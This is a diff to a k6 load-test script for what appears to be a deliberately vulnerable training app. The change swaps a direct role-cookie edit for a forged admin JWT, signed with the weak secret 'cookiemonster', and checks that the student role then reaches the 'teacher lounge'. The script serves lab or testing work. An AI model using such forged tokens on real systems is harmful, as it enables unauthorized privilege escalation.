@@ -87,11 +87,12 @@ export function cookieFlow() {
   check(deniedRes, { 'teacher lounge denied for student role': (r) => r.status === 403 });
   sleep(thinkTime(3, 8)); // this is the "notice the cookie, think about it" pause
 
-  // The actual exploit: edit the role cookie directly, like DevTools would.
-  jar.set(`${BASE}/`, 'role', 'admin');
+  // The actual exploit: set forged JWT token with role=admin (secret: "cookiemonster")
+  const FORGED_ADMIN_TOKEN = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwicm9sZSI6ImFkbWluIn0.vz33l_-9rS2hZwKRGDizn7V5Ksw4qPRukUeOq9wSmUs';
+  jar.set(`${BASE}/`, 'token', FORGED_ADMIN_TOKEN);
 
   const grantedRes = http.get(`${BASE}/teacher-lounge`, { headers });
-  const okExploit = check(grantedRes, { 'teacher lounge granted after cookie edit': (r) => r.status === 200 });
+  const okExploit = check(grantedRes, { 'teacher lounge granted after token exploit': (r) => r.status === 200 });
   if (okExploit) cookieExploitSuccessCount.add(1);
 
   sleep(thinkTime(1, 2));
